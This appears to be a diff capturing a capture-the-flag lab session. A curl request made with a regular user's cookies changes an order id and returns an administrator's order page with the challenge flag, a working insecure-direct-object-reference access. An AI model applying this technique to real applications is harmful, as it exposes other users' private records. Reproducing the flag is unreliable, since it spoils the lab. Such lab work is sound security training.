@@ -1,0 +1,26 @@
+└─$ curl -sS -b /tmp/alice.jar 'http://app.lab.test/orders.php?id=2'
+
+<!doctype html>
+<html lang="zh-CN">
+<head>
+  <meta charset="utf-8">
+  <title>订单详情</title>
+  <style>
+    body{font-family:system-ui,sans-serif;max-width:960px;margin:40px auto;padding:0 20px;background:#f4f6f8;color:#20252a}
+    nav{display:flex;gap:14px;flex-wrap:wrap;margin:18px 0} a{color:#075ea8}
+    .card{background:white;border:1px solid #d8dee4;border-radius:10px;padding:20px;margin:16px 0}
+    input,textarea{width:100%;box-sizing:border-box;padding:9px;margin:6px 0 14px}
+    button{padding:9px 16px} code{background:#eef2f5;padding:2px 5px}
+  </style>
+</head>
+<body>
+  <h1>订单详情</h1>
+  <div>当前用户：alice / user</div>
+  <nav>
+    <a href="/">首页</a><a href="/orders.php?id=1">订单</a><a href="/logout.php">退出</a>
+  </nav>
+  <div class="card"><p>订单：管理员采购单</p><p>flag{11-4763c8a903cd88aaafec7c983d00b85da062faac56e15f0f423c2b1a41b99989}</p></div>
+</body>
+</html>
+
+[0]
